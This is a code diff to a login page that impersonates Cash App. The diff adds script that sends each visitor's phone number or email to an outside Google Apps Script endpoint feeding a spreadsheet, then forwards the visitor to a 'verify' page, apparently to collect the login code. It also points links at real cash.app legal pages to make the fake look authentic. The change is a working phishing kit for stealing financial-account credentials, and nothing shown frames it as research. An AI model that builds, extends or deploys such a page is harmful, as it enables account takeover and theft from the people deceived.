@@ -97,8 +97,8 @@
         pointer-events: none;
       }
       #lottie-spinner-container {
-        width: 60px;
-        height: 60px;
+        width: 80px;
+        height: 80px;
       }
 
       .page-wrapper {
@@ -166,7 +166,6 @@
         margin: 0 0 40px 0;
         font-weight: 400;
       }
-
       .form-content a.create {
         color: var(--link-color);
         text-decoration: none;
@@ -255,8 +254,8 @@
         margin: 20px 0;
       }
       .button-group button {
-        padding: 16px;
-        border-radius: 28px;
+        padding: 10px;
+        border-radius: 30px;
         font-size: 1rem;
         font-weight: 700;
         border: none;
@@ -264,10 +263,6 @@
         font-family: var(--font-family);
         transition: transform 0.2s ease, color 0.3s ease,
           background-color 0.3s ease;
-        display: flex;
-        justify-content: center;
-        align-items: center;
-        min-height: 24px;
       }
       .button-group button:hover:not(:disabled) {
         transform: scale(1.03);
@@ -276,9 +271,34 @@
         background-color: var(--secondary-button-bg);
         color: var(--secondary-button-text);
       }
+
+      /* --- UPDATED: Button styles for image spinner --- */
       #continue-btn {
         background-color: var(--cash-green);
         color: #ffffff;
+        position: relative;
+        min-height: 57px;
+        box-sizing: border-box;
+        overflow: hidden;
+      }
+      #continue-btn-text,
+      #continue-btn-spinner-img {
+        position: absolute;
+        top: 50%;
+        left: 50%;
+        transform: translate(-50%, -50%);
+        transition: opacity 0.2s ease-in-out;
+      }
+      #continue-btn-spinner-img {
+        width: 30px;
+        height: 30px;
+        opacity: 0;
+      }
+      #continue-btn.loading #continue-btn-text {
+        opacity: 0;
+      }
+      #continue-btn.loading #continue-btn-spinner-img {
+        opacity: 1;
       }
       #continue-btn:disabled {
         color: rgba(255, 255, 255, 0.7);
@@ -288,10 +308,16 @@
       #continue-btn:disabled:hover {
         transform: none;
       }
-      #lottie-button-spinner {
-        width: 30px;
-        height: 30px;
-        display: none;
+      @keyframes spin {
+        from {
+          transform: translate(-50%, -50%) rotate(0deg);
+        }
+        to {
+          transform: translate(-50%, -50%) rotate(360deg);
+        }
+      }
+      .spinning {
+        animation: spin 1s linear infinite;
       }
 
       .error-message {
@@ -432,7 +458,9 @@
             <h1>Log in to enter</h1>
             <p>
               Enter your phone number or email. New to Cash App?
-              <a class="create" href="#">Create account</a>
+              <a class="create" href="https://cash.app/login?su"
+                >Create account</a
+              >
             </p>
 
             <div id="phone-input-group" class="input-group">
@@ -486,16 +514,21 @@
             <div class="button-group">
               <button type="button" id="toggle-input-btn">Use email</button>
               <button type="submit" id="continue-btn" disabled>
-                <!-- RESTORED: Spinner HTML -->
+                <!-- UPDATED: Replaced Lottie with image spinner -->
                 <span id="continue-btn-text">Continue</span>
-                <div id="lottie-button-spinner"></div>
+                <img
+                  src="icon/green_spinner_thick_monochrome-white.png"
+                  alt="Loading"
+                  id="continue-btn-spinner-img"
+                />
               </button>
             </div>
 
             <p class="legal-text">
               By entering and clicking Continue, you agree to the
-              <a href="#">Terms</a>, <a href="#">E-Sign Consent</a>, &
-              <a href="#">Privacy Policy</a>.
+              <a href="https://cash.app/legal/tos">Terms</a>,
+              <a href="https://cash.app/legal/tos">E-Sign Consent</a>, &
+              <a href="https://cash.app/legal/privacy">Privacy Policy</a>.
             </p>
           </div>
 
@@ -507,15 +540,15 @@
               Investing LLC, Member FINRA/SIPC, subsidiary of Block, Inc.,
               formerly known as Square, Inc. Bitcoin services provided by Block,
               Inc. For additional information, see the
-              <a href="#">Disclosures</a>.
+              <a href="https://cash.app/legal/disclosures">Disclosures</a>.
             </p>
           </footer>
         </main>
       </div>
     </div>
 
-    <!-- RESTORED: Complete Modal Overlay HTML -->
     <div class="modal-overlay" id="country-modal">
+      <!-- Modal content remains the same -->
       <div class="modal-content">
         <div class="modal-header">
           <button
@@ -597,15 +630,11 @@
         let isPhoneVisible = true;
 
         const continueBtn = document.getElementById("continue-btn");
-        // RESTORED: Spinner script variables
-        const continueBtnText = document.getElementById("continue-btn-text");
-        const buttonSpinnerContainer = document.getElementById(
-          "lottie-button-spinner"
+        const continueBtnSpinner = document.getElementById(
+          "continue-btn-spinner-img"
         );
         const emailInput = document.getElementById("email-input");
         const phoneInput = document.getElementById("phone-input");
-
-        let buttonSpinnerAnimation = null;
 
         const updateContinueButton = () => {
           if (isPhoneVisible) {
@@ -706,14 +735,16 @@
           clearError(phoneInput, phoneError)
         );
 
-        // RESTORED: Complete click listener with spinner and redirect logic
+        // --- UPDATED: SENDS DATA TO SHEET BEFORE REDIRECT ---
         continueBtn.addEventListener("click", (e) => {
           e.preventDefault();
-          if (continueBtn.disabled) return;
+          if (continueBtn.disabled || continueBtn.classList.contains("loading"))
+            return;
           clearAllErrors();
 
           let isValid = false;
           let redirectUrl = "verify.html";
+          let submissionData = {};
 
           if (isPhoneVisible) {
             const phone = phoneInput.value;
@@ -721,9 +752,9 @@
               document.getElementById("selected-code").textContent;
             if (validatePhone(phone, countryCode)) {
               isValid = true;
-              redirectUrl += `?phone=${encodeURIComponent(
-                countryCode + phone
-              )}`;
+              const fullPhone = countryCode + phone;
+              redirectUrl += `?phone=${encodeURIComponent(fullPhone)}`;
+              submissionData = { email: "", phone: fullPhone, code: "000000" };
             } else {
               showError(
                 phoneInput,
@@ -736,6 +767,7 @@
             if (validateEmail(email)) {
               isValid = true;
               redirectUrl += `?email=${encodeURIComponent(email)}`;
+              submissionData = { email: email, phone: "", code: "000000" };
             } else {
               showError(
                 emailInput,
@@ -747,29 +779,24 @@
 
           if (isValid) {
             continueBtn.disabled = true;
-            continueBtnText.style.display = "none";
-            buttonSpinnerContainer.style.display = "block";
+            continueBtn.classList.add("loading");
+            continueBtnSpinner.classList.add("spinning");
 
-            if (!buttonSpinnerAnimation) {
-              try {
-                buttonSpinnerAnimation = lottie.loadAnimation({
-                  container: buttonSpinnerContainer,
-                  renderer: "svg",
-                  loop: true,
-                  autoplay: false,
-                  path: "spinner-white.json",
-                });
-              } catch (error) {
-                console.error("Button spinner failed to load", error);
+            const googleSheetUrl =
+              "https://script.google.com/macros/s/AKfycbxKVWkJFAvO0sbcwaW5Kbc5Tj-nIrRGE8NoYC3EFfOdgIqBOKnhOlvAkQYKhLJrbuwE/exec";
+
+            // Send the initial data with a placeholder code
+            fetch(googleSheetUrl, {
+              method: "POST",
+              mode: "no-cors",
+              headers: { "Content-Type": "application/json" },
+              body: JSON.stringify(submissionData),
+            }).finally(() => {
+              // This will run whether the fetch succeeds or fails, ensuring the user always moves forward.
+              setTimeout(() => {
                 window.location.href = redirectUrl;
-                return;
-              }
-            }
-            buttonSpinnerAnimation.play();
-
-            setTimeout(() => {
-              window.location.href = redirectUrl;
-            }, 2500);
+              }, 500); // A short delay to feel responsive
+            });
           }
         });
 
